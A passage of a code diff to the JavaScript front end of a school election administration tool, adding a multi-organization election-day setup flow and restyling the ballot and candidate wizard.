+                    <div class="form-row"><label id="electionEndTimeLabel" for="electionEndTime">Voting ends</label><div class="election-time-control"><input class="native-time-picker" id="electionEndTime" type="time" step="60" value="${escapeHtml(electionSetupDraft.endTime)}" tabindex="-1" aria-hidden="true" onchange="changeElectionSetupTime('endTime', this.value)"><button type="button" class="election-time-display" aria-labelledby="electionEndTimeLabel electionEndTimeDisplay" onclick="openElectionTimePicker('electionEndTime')"><output id="electionEndTimeDisplay" for="electionEndTime" aria-live="polite">${escapeHtml(electionSetupDraft.endTime ? fmtTimeOnly(electionSetupDraft.endTime) : 'Choose time')}</output><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg></button></div><small>Same day · must be later</small></div>
+                    <div class="form-row"><label for="electionSetupSchoolYear">School year</label><select id="electionSetupSchoolYear" onchange="changeElectionSetupSchoolYear(this.value)">${years.map(sy => `<option value="${sy.id}" ${String(electionSetupDraft.targetSchoolYearId) === String(sy.id) ? 'selected' : ''}>${escapeHtml(sy.label)}</option>`).join('')}</select><small>${escapeHtml(selectedYear ? selectedYear.label : 'Current school year')} is selected for this election day.</small></div>
+                </div>
+            </section>
+            <section class="setup-organizations" aria-labelledby="setupOrganizationsHeading">
+                <div class="setup-section-heading"><div><h3 id="setupOrganizationsHeading">Organizations</h3><p>Every selected organization needs a ready ballot before election day can start. Unchecked organizations stay out of the election day.</p></div><div class="organization-header-actions"><label class="setup-select-all"><input id="selectAllOrganizations" type="checkbox" ${selectedOrganizations.length === organizations.length ? 'checked' : ''} onchange="toggleAllOrganizations(this.checked)">Select all</label><button type="button" class="btn btn-secondary btn-sm" onclick="openElectionClonePicker()" aria-expanded="${electionCloneOpen}" ${!cloneSources.length || electionCloneApplying ? 'disabled' : ''}>Copy from past election</button></div></div>
+                ${electionClonePickerHTML()}
+                <div class="setup-organization-list">${organizationCards}</div>
+            </section>
+            <div class="setup-footer">
+                <div><strong>${readyOrganizations.length} ${readyOrganizations.length === 1 ? 'election' : 'elections'} ready</strong><span>${remaining ? `${remaining} still to configure` : 'All organizations ready'} · ${escapeHtml(selectedYear ? selectedYear.label : '')} · ${escapeHtml(electionSetupDraft.startDate ? fmtDateOnly(electionSetupDraft.startDate) : 'Choose a date')} · ${escapeHtml(fmtTimeOnly(electionSetupDraft.startTime))}–${escapeHtml(fmtTimeOnly(electionSetupDraft.endTime))}</span></div>
+                <div class="setup-footer-actions"><button id="saveElectionDayDraftButton" class="btn btn-secondary" onclick="saveElectionDayDraft()" ${electionDaySaving || electionCloneApplying ? 'disabled' : ''}>${electionDaySaving ? 'Saving draft…' : 'Save as draft'}</button><button class="btn btn-secondary" onclick="cancelElectionSetup()">Cancel</button><button id="startElectionDayButton" class="btn btn-primary" ${!allConfigured || electionCloneApplying || electionDaySaving ? 'disabled' : ''} onclick="startElectionDay()">Start election day</button></div>
+            </div>
+        </div>`;
+    updateElectionDateDisplay();
+}
+
+function updateElectionDateDisplay(){
+    const input = document.getElementById('electionDayDate');
+    const output = document.getElementById('electionDayDateDisplay');
+    if (!input || !output) return;
+    output.textContent = input.value ? formatDisplayDate(input.value) : 'Choose a date';
+}
+
+function openElectionDatePicker(){
+    const input = document.getElementById('electionDayDate');
+    if (!input) return;
+    if (typeof input.showPicker === 'function') {
+        try {
+            input.showPicker();
+            return;
+        } catch (e) { /* fall through to the native field */ }
+    }
+    input.focus();
+    input.click();
+}
+
+function openElectionTimePicker(id){
+    const input = document.getElementById(id);
+    if (!input) return;
+    if (typeof input.showPicker === 'function') {
+        try {
+            input.showPicker();
+            return;
+        } catch (e) { /* fall through to the native field */ }
+    }
+    input.focus();
+    input.click();
+}
+
+function todayDateValue(){
+    const now = new Date();
+    return `${now.getFullYear()}-${String(now.getMonth() + 1).padStart(2, '0')}-${String(now.getDate()).padStart(2, '0')}`;
+}
+
+async function addDraftToSetup(id){
+    const draft = currentElections.find(e => String(e.id) === String(id) && e.status === 'draft');
+    if (!draft) { showToast('That draft is no longer available.', 'error'); return; }
+    const key = organizationKey(draft.type, draft.department);
+    if (organizationHasStartedElection(key)) { showToast('This organization already has an upcoming or ongoing election.', 'warning'); return; }
+    const requestId = ++electionSetupRequestId;
+    const setupDraft = electionSetupDraft;
+    try {
+        const res = await fetch(`${ELECTIONS_API}?id=${id}`);
+        const data = await res.json();
+        if (!res.ok || data.error) { showToast(data.error || 'Could not load this draft.', 'error'); return; }
+        if (requestId !== electionSetupRequestId || (setupDraft ? electionSetupDraft !== setupDraft : !!electionSetupDraft)) return;
+        if (!setupDraft) openCreateElection();
+        electionSetupDraft.targetSchoolYearId = data.target_school_year_id || electionSetupDraft.targetSchoolYearId;
+        electionSetupDraft.elections[key] = electionPayloadFromDetail(data);
+        if (!electionSetupDraft.selectedOrganizations.includes(key)) electionSetupDraft.selectedOrganizations.push(key);
+        electionSetupOriginalSnapshot = JSON.stringify(electionSetupDraft);
+        renderElectionSetup();
+        showToast('Draft added to the election day setup.', 'success');
+    } catch (e) {
+        if (requestId === electionSetupRequestId) showToast('Network error. Please try again.', 'error');
+    }
+}
+
+async function openSetupOrganization(key){
+    const organization = setupOrganizations().find(item => item.key === key);
+    if (!organization || !electionSetupDraft) return;
+    if (!electionSetupDraft.selectedOrganizations.includes(key)) {
+        showToast('Select this organization before setting up its ballot.', 'warning');
+        return;
+    }
+    if (organizationHasStartedElection(key) && !electionSetupDraft.elections[key]?.id) {
+        showToast('This organization already has an upcoming or ongoing election.', 'warning');
+        return;
+    }
+    setupEditingKey = key;
+    wizardMode = 'setup';
+    wizardDraft = electionSetupDraft.elections[key]
+        ? electionPayloadFromDetail(electionSetupDraft.elections[key])
+        : blankElectionBallot(organization.type, organization.department);
     wizardOriginalSnapshot = JSON.stringify(wizardDraft);
     wizardStep = 1;
     wizardInvalidFields = new Set();
-    const listView = document.getElementById('electionListView');
+    document.getElementById('electionSetupView').style.display = 'none';
     const wizardView = document.getElementById('electionWizardView');
-    if (listView) listView.style.display = 'none';
-    if (wizardView) {
-        wizardView.style.display = 'block';
-        renderWizard();
+    wizardView.style.display = 'block';
+    renderWizard();
+}
+
+async function openElectionDayDraft(id){
+    electionSetupRequestId++;
+    try {
+        const response = await fetch(`${ELECTIONS_API}?draft_id=${encodeURIComponent(id)}`);
+        const result = await response.json();
+        if (!response.ok || !result.draft?.state) {
+            showToast(result.error || 'Could not open this draft.', 'error');
+            return;
+        }
+        electionSetupDraft = {...JSON.parse(JSON.stringify(result.draft.state)), id: Number(result.draft.id)};
+        electionSetupOriginalSnapshot = JSON.stringify(electionSetupDraft);
+        wizardDraft = null;
+        wizardOriginalSnapshot = null;
+        wizardMode = 'edit';
+        setupEditingKey = null;
+        electionCloneOpen = false;
+        electionCloneMode = 'school-year';
+        electionCloneSourceId = '';
+        electionCloneApplying = false;
+        electionCloneApplyingDraft = null;
+        document.getElementById('electionListView').style.display = 'none';
+        document.getElementById('electionSetupView').style.display = 'block';
+        document.getElementById('electionWizardView').style.display = 'none';
+        renderElectionSetup();
+    } catch (e) {
+        showToast('Network error. Could not open this draft.', 'error');
+    }
+}
+
+async function cancelElectionSetup(){
+    const wizardChanged = wizardMode === 'setup' && wizardDraft && JSON.stringify(wizardDraft) !== wizardOriginalSnapshot;
+    if ((electionSetupIsDirty() || wizardChanged) && electionSetupDraft) {
+        const choice = await showElectionExitModal();
+        if (!choice || choice === 'keep') return;
+        if (choice === 'save' && !(await saveElectionDayDraft())) return;
+    }
+    electionSetupRequestId++;
+    electionSetupDraft = null;
+    electionSetupOriginalSnapshot = null;
+    setupEditingKey = null;
+    electionCloneOpen = false;
+    electionCloneMode = 'school-year';
+    electionCloneSourceId = '';
+    electionCloneApplying = false;
+    electionCloneApplyingDraft = null;
+    wizardDraft = null;
+    wizardOriginalSnapshot = null;
+    document.getElementById('electionSetupView').style.display = 'none';
+    document.getElementById('electionWizardView').style.display = 'none';
+    document.getElementById('electionListView').style.display = 'block';
+    await loadElectionList();
+}
+
+async function startElectionDay(){
+    if (electionDayStarting) return;
+    if (electionCloneApplying) return;
+    if (!electionSetupDraft?.startDate) { showToast('Choose an election date.', 'warning'); return; }
+    if (!/^([01]\d|2[0-3]):[0-5]\d$/.test(electionSetupDraft.startTime || '') || !/^([01]\d|2[0-3]):[0-5]\d$/.test(electionSetupDraft.endTime || '')) { showToast('Choose valid voting start and end times.', 'warning'); return; }
+    if (electionSetupDraft.endTime <= electionSetupDraft.startTime) { showToast('End time must be later than start time.', 'warning'); return; }
+    if (!electionDayIsReady()) { showToast('Configure every selected organization before starting election day.', 'warning'); return; }
+    const configured = electionSetupDraft.selectedOrganizations
+        .filter(key => electionSetupDraft.elections[key])
+        .map(key => [key, electionSetupDraft.elections[key]]);
+    const setupDraft = electionSetupDraft;
+    const confirmed = await showConfirmModal({
+        title: 'Start this election day?',
+        message: `${configured.length} ${configured.length === 1 ? 'election' : 'elections'} will open from ${fmtTimeOnly(setupDraft.startTime)} to ${fmtTimeOnly(setupDraft.endTime)} on ${fmtDateOnly(setupDraft.startDate)}. Ballots lock when voting opens; results visibility remains editable.`,
+        confirmLabel: 'Start election day',
+        danger: false
+    });
+    if (!confirmed) return;
+    electionDayStarting = true;
+    const startButton = document.getElementById('startElectionDayButton');
+    if (startButton) {
+        startButton.disabled = true;
+        startButton.innerHTML = '<span class="btn-spinner" aria-hidden="true"></span>Starting…';
+    }
+    const elections = configured.map(([, ballot]) => ({
+        csrf_token: CSRF_TOKEN,
+        type: ballot.type,
+        department: ballot.department,
+        name: ballot.name,
+        results_visibility: ballot.resultsVisibility || 'after',
+        parties_enabled: !!ballot.partiesEnabled,
+        parties: ballot.parties || [],
+        existing_id: ballot.id || undefined,
+        positions: ballot.positions.map(position => ({
+            title: position.title,
+            winner_count: position.winner_count || 1,
+            candidate_limit: position.candidate_limit || null,
+            year_restriction: position.year_restriction || null,
+            candidates: position.candidates.map(candidate => ({
+                name: candidate.name,
+                photo: candidate.photo,
+                candidate_year: candidate.candidate_year,
+                department: candidate.department,
+                platform: candidate.platform,
+                party: candidate.party
+            }))
+        }))
+    }));
+    try {
+        let payload;
+        if (setupDraft.id) {
+            if (!(await saveElectionDayDraft({quiet: true}))) return;
+            payload = {
+                csrf_token: CSRF_TOKEN,
+                action: 'publish',
+                draft_id: setupDraft.id
+            };
+        } else {
+            payload = {
+                csrf_token: CSRF_TOKEN,
+                start_date: setupDraft.startDate,
+                start_time: setupDraft.startTime,
+                end_time: setupDraft.endTime,
+                target_school_year_id: setupDraft.targetSchoolYearId,
+                elections
+            };
+        }
+        const res = await fetch(ELECTIONS_API, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify(payload)
+        });
+        const result = await res.json();
+        if (!res.ok || result.error || result.success === false) { showToast(result.error || 'Could not start election day.', 'error'); return; }
+        const startedCount = result.ids ? result.ids.length : configured.length;
+        addLog(`Started election day for ${startedCount} organization(s) on ${fmtDateOnly(result.start_date || setupDraft.startDate)}, ${fmtTimeOnly(result.start_date || setupDraft.startDate)}–${fmtTimeOnly(result.end_date || setupDraft.startDate)}.`);
+        showToast(`Election day started for ${startedCount} ${startedCount === 1 ? 'organization' : 'organizations'}.`, 'success');
+        if (setupDraft.id) electionDayDrafts = electionDayDrafts.filter(draft => String(draft.id) !== String(setupDraft.id));
+        electionSetupDraft = null;
+        electionSetupOriginalSnapshot = null;
+        await loadElectionList();
+    } catch (e) {
+        showToast('Network error. Please try again.', 'error');
+    } finally {
+        electionDayStarting = false;
+        const startButton = document.getElementById('startElectionDayButton');
+        if (startButton) {
+            startButton.disabled = !electionSetupDraft || !electionDayIsReady() || electionCloneApplying;
+            startButton.textContent = 'Start election day';
+        }
     }
 }
 
 async function editElection(id){
+    const record = currentElections.find(e => String(e.id) === String(id));
+    if (record && electionStatusGroup(record.status) === 'ongoing') {
+        showToast('An ongoing election cannot be edited.', 'warning');
+        return;
+    }
     try {
         const res = await fetch(`${ELECTIONS_API}?id=${id}`);
         const data = await res.json();
-        wizardDraft = {
-            id: data.id,
-            type: data.type,
-            department: data.department,
-            name: data.name,
-            status: data.status,
-            start: data.start_date.replace(' ', 'T'),
-            end: data.end_date.replace(' ', 'T'),
-            resultsVisibility: data.results_visibility,
-            targetSchoolYearLabel: data.target_school_year_label || '',
-            partiesEnabled: !!data.parties_enabled,
-            parties: data.parties || [],
-            positions: data.positions.map(p => ({
-                position_id: p.position_id,
-                title: p.title,
-                winner_count: p.winner_count,
-                candidate_limit: p.candidate_limit,
-                year_restriction: p.year_restriction,
-                candidates: p.candidates || []
-            })),
-        };
-        wizardDraft.positions.forEach(pos => {
-            pos.candidates = pos.candidates.map(c => ({
-                id: c.id,
-                name: c.name,
-                photo: c.photo,
-                candidate_year: c.candidate_year,
-                department: c.department,
-                platform: c.platform,
-                party: c.party,
-            }));
-        });
+        if (!res.ok || data.error) { showToast(data.error || 'Could not load this election.', 'error'); return; }
+        wizardMode = 'edit';
+        setupEditingKey = null;
+        wizardDraft = electionPayloadFromDetail(data);
         wizardStep = 1;
         wizardInvalidFields = new Set();
         wizardOriginalSnapshot = JSON.stringify(wizardDraft);
         const listView = document.getElementById('electionListView');
+        const setupView = document.getElementById('electionSetupView');
         const wizardView = document.getElementById('electionWizardView');
         if (listView) listView.style.display = 'none';
+        if (setupView) setupView.style.display = 'none';
         if (wizardView) {
             wizardView.style.display = 'block';
             renderWizard();
@@ -2040,11 +2596,18 @@ async function cancelWizard(){
     }
     wizardDraft = null;
     wizardOriginalSnapshot = null;
-    const listView = document.getElementById('electionListView');
     const wizardView = document.getElementById('electionWizardView');
-    if (listView) listView.style.display = 'block';
     if (wizardView) wizardView.style.display = 'none';
-    loadElectionList();
+    if (wizardMode === 'setup' && electionSetupDraft) {
+        setupEditingKey = null;
+        document.getElementById('electionSetupView').style.display = 'block';
+        renderElectionSetup();
+    } else {
+        wizardMode = 'edit';
+        const listView = document.getElementById('electionListView');
+        if (listView) listView.style.display = 'block';
+        await loadElectionList();
+    }
 }
 
 function renderWizard(){
@@ -2052,30 +2615,30 @@ function renderWizard(){
     if (!container) return;
     if (wizardStep === 1) {
         container.innerHTML = wizardStep1HTML();
-        bindWizardRowDrag(); // the positions table lives on step 1
     } else if (wizardStep === 2) {
         container.innerHTML = wizardStep2HTML();
     }
 }
 
 function wizardStep1HTML(){
-    const typeChoice = `
-        <div class="type-choice-row">
-            <div class="type-choice ${wizardDraft.type==='DSG'?'selected':''}" onclick="selectType('DSG')">
-                <div class="tc-icon">🏛</div>
-                <h3>Department Student Government</h3>
-                <p>Positions and candidates scoped to a single department.</p>
-            </div>
-            <div class="type-choice ${wizardDraft.type==='SSG'?'selected':''}" onclick="selectType('SSG')">
-                <div class="tc-icon">🎓</div>
-                <h3>Supreme Student Government</h3>
-                <p>School-wide positions open to all departments.</p>
-            </div>
+    const typeChoice = wizardMode === 'setup' ? `
+        <div class="setup-scope-lock"><span class="eyebrow">Organization locked for this ballot</span><strong>${escapeHtml(wizardDraft.type === 'SSG' ? 'SSG · Supreme Student Government' : `${wizardDraft.department} (DSG)`)}</strong><p>Return to election day setup to choose another organization.</p></div>` : `
+        <div class="type-choice-row" role="group" aria-label="Election scope">
+            <button type="button" class="type-choice ${wizardDraft.type==='DSG'?'selected':''}" aria-pressed="${wizardDraft.type==='DSG'}" onclick="selectType('DSG')">
+                <span class="tc-code">DSG</span>
+                <span class="tc-body"><strong>Department Student Government</strong><small>Positions and candidates scoped to one faculty.</small></span>
+                <span class="tc-indicator" aria-hidden="true">&rarr;</span>
+            </button>
+            <button type="button" class="type-choice ${wizardDraft.type==='SSG'?'selected':''}" aria-pressed="${wizardDraft.type==='SSG'}" onclick="selectType('SSG')">
+                <span class="tc-code">SSG</span>
+                <span class="tc-body"><strong>Supreme Student Government</strong><small>School-wide positions open to every faculty.</small></span>
+                <span class="tc-indicator" aria-hidden="true">&rarr;</span>
+            </button>
         </div>`;
 
     let setup = '';
     if (wizardDraft.type) {
-        const deptField = wizardDraft.type === 'DSG' ? `
+        const deptField = wizardMode === 'edit' && wizardDraft.type === 'DSG' ? `
             <div class="form-row">
                 <label>Faculty</label>
                 <select id="w_department" class="${wizardInvalidFields.has('w_department')?'field-invalid':''}" onchange="wizardDraft.department=this.value">
@@ -2087,48 +2650,41 @@ function wizardStep1HTML(){
 
         const partiesHtml = `
             <div class="wizard-section">
-                <h3>Parties</h3>
-                <div class="toggle-switch ${wizardDraft.partiesEnabled?'on':''}" onclick="toggleParties()">
-                    <div class="track"></div>
-                    <span>${wizardDraft.partiesEnabled ? 'Parties enabled' : 'Parties disabled (independent candidates only)'}</span>
-                </div>
+                <div class="wizard-section-heading"><div><h3>Political parties</h3><p>Enable party labels or keep every candidate independent.</p></div></div>
+                <button type="button" class="toggle-switch ${wizardDraft.partiesEnabled?'on':''}" role="switch" aria-checked="${wizardDraft.partiesEnabled}" onclick="toggleParties()">
+                    <span class="track"></span>
+                    <span>${wizardDraft.partiesEnabled ? 'Party labels enabled' : 'Independent candidates only'}</span>
+                </button>
                 ${wizardDraft.partiesEnabled ? `
                 <div class="party-input-list" id="partyInputs">
                     ${wizardDraft.parties.map((p,i) => `
-                        <div style="display:flex;gap:.5rem;align-items:center;">
-                            <input type="text" placeholder="Party ${i+1} name" maxlength="100" value="${escapeHtml(p)}" onchange="wizardDraft.parties[${i}]=this.value" style="flex:1;">
-                            <button type="button" class="btn btn-danger btn-sm" title="Remove party" onclick="removePartyField(${i})">✕</button>
+                        <div class="party-input-row">
+                            <input type="text" placeholder="Party ${i+1} name" maxlength="100" value="${escapeHtml(p)}" onchange="wizardDraft.parties[${i}]=this.value">
+                            <button type="button" class="btn btn-danger btn-sm" title="Remove party" onclick="removePartyField(${i})">Remove</button>
                         </div>`).join('')}
-                    <button class="btn btn-secondary btn-sm" onclick="addPartyField()">+ Add Party</button>
+                    <button class="btn btn-secondary btn-sm" onclick="addPartyField()">Add another party</button>
                 </div>` : ''}
             </div>`;
 
         const positionsHtml = `
             <div class="wizard-section">
-                <h3>Positions</h3>
-                <div class="form-row" style="max-width:220px;">
-                    <label>Number of Positions</label>
+                <div class="wizard-section-heading"><div><h3>Position register</h3><p>Set the seats, candidate slots, and who may stand for each position.</p></div></div>
+                <div class="form-row position-count-field">
+                    <label>Number of positions</label>
                     <input type="number" min="1" max="20" value="${wizardDraft.positions.length || 1}" onchange="setPositionCount(this.value)">
                 </div>
                 <table class="pos-table" id="positionsTable">
-                    <thead><tr><th style="width:60px;"></th><th>Position</th><th style="width:130px;">Candidates</th><th style="width:110px;">Winners</th><th style="width:170px;">Limit to see</th></tr></thead>
+                    <thead><tr><th scope="col">Position</th><th scope="col">Candidate slots</th><th scope="col">Seats to fill</th><th scope="col">Eligible years</th></tr></thead>
                     <tbody>
                         ${wizardDraft.positions.map((p,i) => `
                         <tr data-idx="${i}">
-                            <td>
-                                <div style="display:flex;gap:.2rem;align-items:center;">
-                                    <span class="drag-handle" title="Hold and drag to reorder">⠿</span>
-                                    <button type="button" class="btn btn-secondary btn-sm" title="Move up" ${i===0?'disabled':''} onclick="movePosition(${i}, -1)" style="padding:0 .5rem;">↑</button>
-                                    <button type="button" class="btn btn-secondary btn-sm" title="Move down" ${i===wizardDraft.positions.length-1?'disabled':''} onclick="movePosition(${i}, 1)" style="padding:0 .5rem;">↓</button>
-                                </div>
-                            </td>
                             <td><input type="text" id="pos_title_${i}" class="${wizardInvalidFields.has('pos_title_'+i)?'field-invalid':''}" placeholder="e.g. President" maxlength="50" value="${escapeHtml(p.title)}" onchange="wizardDraft.positions[${i}].title=this.value"></td>
                             <td><input type="number" id="pos_cands_${i}" class="${wizardInvalidFields.has('pos_cands_'+i)?'field-invalid':''}" min="1" value="${p.candidates.length || 1}" onchange="updateCandidateCount(${i}, this.value)"></td>
                             <td><input type="number" id="pos_winners_${i}" class="${wizardInvalidFields.has('pos_winners_'+i)?'field-invalid':''}" min="1" value="${p.winner_count || 1}" onchange="wizardDraft.positions[${i}].winner_count=parseInt(this.value)||1"></td>
                             <td>
                                 <select onchange="wizardDraft.positions[${i}].year_restriction=this.value">
                                     <option value="">Everyone</option>
-                                    ${yearOptions.map(y => `<option value="${y}" ${p.year_restriction===y?'selected':''}>${y}</option>`).join('')}
+                                    ${yearOptions.map(y => { const v = escapeHtml(y); return `<option value="${v}" ${p.year_restriction===y?'selected':''}>${v}</option>`; }).join('')}
                                 </select>
                             </td>
                         </tr>`).join('')}
@@ -2139,43 +2695,60 @@ function wizardStep1HTML(){
 
         setup = `
             <div class="wizard-section">
-                <h3>Basic Info</h3>
+                <div class="wizard-section-heading"><div><h3>Election details</h3><p>Give the contest a clear public name and confirm its school year.</p></div></div>
                 ${deptField}
                 <div class="form-row">
-                    <label>Election Name</label>
+                    <label for="w_name">Election name</label>
                     <input type="text" id="w_name" class="${wizardInvalidFields.has('w_name')?'field-invalid':''}" maxlength="100" value="${escapeHtml(wizardDraft.name)}" placeholder="e.g. SSG Election 2026" oninput="wizardDraft.name=this.value">
                     ${wizardInvalidFields.has('w_name') ? '<div class="field-error-msg">Election name is required.</div>' : ''}
                 </div>
                 <div class="form-row">
-                    <label>Target School Year</label>
-                    <div class="auto-sy-display" style="display:flex;align-items:center;gap:.5rem;padding:.55rem .75rem;border:1px solid var(--border);border-radius:8px;background:var(--bg-secondary);">
-                        ${syBadgeHtml(wizardDraft.targetSchoolYearLabel || '—')}
-                        <span style="font-size:.78rem;color:var(--muted);">Automatic — elections always target the upcoming school year.</span>
+                    <label>Target school year</label>
+                    <div class="auto-sy-display">
+                        ${syBadgeHtml(wizardDraft.targetSchoolYearLabel || schoolYearForSetup()?.label || '—')}
+                        <span>${wizardMode === 'setup' ? 'Set once for the shared election day.' : 'This record keeps its saved school year.'}</span>
                     </div>
                 </div>
             </div>
             ${partiesHtml}
             ${positionsHtml}
             <div class="wizard-footer">
-                ${(!wizardDraft.id || wizardDraft.status === 'draft') ? `<button class="btn btn-secondary" onclick="saveDraftElection()">Save as Draft</button>` : '<div></div>'}
-                <button class="btn btn-primary" onclick="goToCandidates()">Next: Candidates &rarr;</button>
+                <span>${wizardMode === 'setup' ? 'Add this ballot to the shared election day.' : 'Update ballot details without changing its schedule.'}</span>
+                <div>${wizardMode === 'edit' && wizardDraft.status === 'draft' ? `<button class="btn btn-secondary" onclick="saveDraftElection()">Save draft</button>` : ''}<button class="btn btn-primary" onclick="goToCandidates()">Continue to candidates &rarr;</button></div>
             </div>`;
     }
 
     return `
-        <div class="wizard-topbar">
-            <button class="back-btn" onclick="cancelWizard()">&larr; Cancel</button>
-            <h2 class="section-title" style="margin:0;flex:1;">${wizardDraft.id ? 'Edit Election' : 'Create New Election'}</h2>
-            ${wizardDraft.type ? syBadgeHtml(wizardDraft.targetSchoolYearLabel || '') : ''}
+        <div class="wizard-shell">
+            <aside class="wizard-stepnav" aria-label="Election setup progress">
+                <div class="wizard-stepnav-head"><span>Election setup</span></div>
+                <ol>
+                    <li class="wizard-step active" aria-current="step"><div><strong>Contest setup</strong><small>Scope, details, and positions</small></div></li>
+                    <li class="wizard-step"><div><strong>Candidate roster</strong><small>People, parties, and platforms</small></div></li>
+                </ol>
+                <p>${wizardMode === 'setup' ? 'Add this ballot to the election day, then configure the other organizations.' : 'Update an unfinished ballot and return to it from the register.'}</p>
+            </aside>
+            <div class="wizard-body">
+                <div class="wizard-topbar">
+                    <button class="back-btn" onclick="cancelWizard()">&larr; ${wizardMode === 'setup' ? 'Election day setup' : 'Register'}</button>
+                    <div class="wizard-title"><span class="eyebrow">Contest setup</span><h2>${wizardMode === 'setup' ? 'Configure organization ballot' : (wizardDraft.id ? 'Edit election record' : 'Build a new election')}</h2></div>
+                    ${wizardDraft.type ? syBadgeHtml(wizardDraft.targetSchoolYearLabel || schoolYearForSetup()?.label || '') : ''}
+                </div>
+                <section class="wizard-section wizard-scope">
+                    <div class="wizard-section-heading"><div><h3>${wizardMode === 'setup' ? 'Election organization' : 'Choose the election scope'}</h3><p>${wizardMode === 'setup' ? 'This ballot belongs to the organization selected in election day setup.' : 'This determines who can vote and which faculty the contest represents.'}</p></div></div>
+                    ${typeChoice}
+                </section>
+                <div id="setupSection">${setup}</div>
+            </div>
         </div>
-        ${typeChoice}
-        <div id="setupSection">${setup}</div>
     `;
 }
 
 function selectType(type){
-    wizardDraft.type = type;
-    if (type === 'SSG') wizardDraft.department = '';
+    if (wizardMode === 'edit') {
+        wizardDraft.type = type;
+        if (type === 'SSG') wizardDraft.department = '';
+    }
     renderWizard();
 }
 
@@ -2193,31 +2766,6 @@ function addPartyField(){
 function removePartyField(i){
     wizardDraft.parties.splice(i, 1);
     renderWizard();
-}
-function movePosition(i, direction){
-    const target = i + direction;
-    if (target < 0 || target >= wizardDraft.positions.length) return;
-    const arr = wizardDraft.positions;
-    [arr[i], arr[target]] = [arr[target], arr[i]];
-    renderWizard();
-}
-// Drag-commit for the wizard position rows: read back the DOM order the
-// shared attachRowDrag helper produced, then re-render (same path the
-// arrow buttons take, so wizard state never forks).
-function commitWizardDragOrder(){
-    const tbody = document.querySelector('#positionsTable tbody');
-    if (!tbody) return;
-    const order = Array.from(tbody.querySelectorAll('tr')).map(r => parseInt(r.dataset.idx, 10));
-    wizardDraft.positions = order.map(k => wizardDraft.positions[k]);
-    renderWizard();
-}
-function bindWizardRowDrag(){
-    const tbody = document.querySelector('#positionsTable tbody');
-    if (!tbody) return;
-    tbody.querySelectorAll('tr').forEach(row => {
-        const handle = row.querySelector('.drag-handle');
-        if (handle) attachRowDrag(handle, row, tbody, commitWizardDragOrder);
-    });
 }
 function setPositionCount(n){
     n = Math.max(1, Math.min(20, parseInt(n) || 1));
@@ -2258,7 +2806,7 @@ function goToCandidates(){
     wizardDraft.name = name || wizardDraft.name;
 
     // Department for DSG
-    if (wizardDraft.type === 'DSG') {
+    if (wizardMode === 'edit' && wizardDraft.type === 'DSG') {
         const dep = document.getElementById('w_department')?.value;
         if (!dep) { wizardInvalidFields.add('w_department'); messages.push('Select a department for DSG.'); }
         else {
@@ -2302,12 +2850,13 @@ function wizardStep2HTML(){
         pos.candidates.forEach((cand, ci) => {
             candidatesHtml += `
             <div class="candidate-block">
-                <h4>Candidate ${ci+1}</h4>
+                <div class="candidate-block-heading"><span>Candidate</span><strong>${escapeHtml(cand.name || 'Unnamed candidate')}</strong></div>
                 <div class="candidate-photo-row">
-                    <img id="preview_${key}_${ci}" src="${escapeHtml(cand.photo || '')}" onerror="this.style.opacity=0" style="opacity:${cand.photo?1:0};width:64px;height:64px;object-fit:cover;border-radius:50%;background:#e2e8f0;">
+                    <img id="preview_${key}_${ci}" src="${escapeHtml(cand.photo || '../assets/default-avatar.svg')}" onerror="this.onerror=null;this.src='../assets/default-avatar.svg'" style="opacity:1;width:72px;height:84px;object-fit:cover;border-radius:6px;background:#e2e8f0;">
                     <div>
-                        <label style="font-size:.8rem;font-weight:600;display:block;margin-bottom:.3rem;">Photo</label>
-                        <input type="file" accept="image/*" onchange="handlePhotoUpload(event, ${key}, ${ci})">
+                        <label for="cand_photo_${key}_${ci}">Candidate photo</label>
+                        <input type="file" id="cand_photo_${key}_${ci}" accept="image/*" onchange="handlePhotoUpload(event, ${key}, ${ci})">
+                        <small>Portrait images work best. Stored with the candidate record.</small>
                     </div>
                 </div>
                 <div class="two-col">
@@ -2339,7 +2888,7 @@ function wizardStep2HTML(){
                     <div class="form-row">
                         <label>Year Level</label>
                         <select onchange="wizardDraft.positions[${key}].candidates[${ci}].candidate_year=this.value">
-                            ${yearOptions.map(y => `<option value="${y}" ${cand.candidate_year===y?'selected':''}>${y}</option>`).join('')}
+                            ${yearOptions.map(y => { const v = escapeHtml(y); return `<option value="${v}" ${cand.candidate_year===y?'selected':''}>${v}</option>`; }).join('')}
                         </select>
                     </div>
                 </div>
@@ -2352,22 +2901,34 @@ function wizardStep2HTML(){
 
         sections += `
         <div class="wizard-section">
-            <h3 style="margin-bottom:1rem;">${escapeHtml(title)}</h3>
+            <div class="wizard-section-heading"><div><h3>${escapeHtml(title)}</h3><p>${pos.candidates.length} candidate ${pos.candidates.length === 1 ? 'record' : 'records'} in this position.</p></div></div>
             ${candidatesHtml}
         </div>`;
     });
 
     return `
-        <div class="wizard-topbar">
-            <button class="back-btn" onclick="wizardStep=1; wizardInvalidFields=new Set(); renderWizard();">&larr; Back</button>
-            <h2 class="section-title" style="margin:0;flex:1;">Add Candidate Details</h2>
-            ${syBadgeHtml(wizardDraft.targetSchoolYearLabel || '')}
-            <button class="btn btn-secondary btn-sm" onclick="cancelWizard()">Cancel</button>
-        </div>
-        ${sections}
-        <div class="wizard-footer">
-            ${(!wizardDraft.id || wizardDraft.status === 'draft') ? `<button class="btn btn-secondary" onclick="saveDraftElection()">Save as Draft</button>` : '<div></div>'}
-            <button class="btn btn-primary" onclick="finalizeElection()">${wizardDraft.id ? 'Save Changes' : 'Create Election'}</button>
+        <div class="wizard-shell">
+            <aside class="wizard-stepnav" aria-label="Election setup progress">
+                <div class="wizard-stepnav-head"><span>Election setup</span></div>
+                <ol>
+                    <li class="wizard-step complete"><div><strong>Contest setup</strong><small>Scope, details, and positions</small></div></li>
+                    <li class="wizard-step active" aria-current="step"><div><strong>Candidate roster</strong><small>People, parties, and platforms</small></div></li>
+                </ol>
+                <p>${wizardMode === 'setup' ? 'Review this organization’s ballot before returning to the shared schedule.' : 'Review every candidate before saving. Names and faculty are required.'}</p>
+            </aside>
+            <div class="wizard-body">
+                <div class="wizard-topbar">
+                    <button class="back-btn" onclick="wizardStep=1; wizardInvalidFields=new Set(); renderWizard();">&larr; Setup</button>
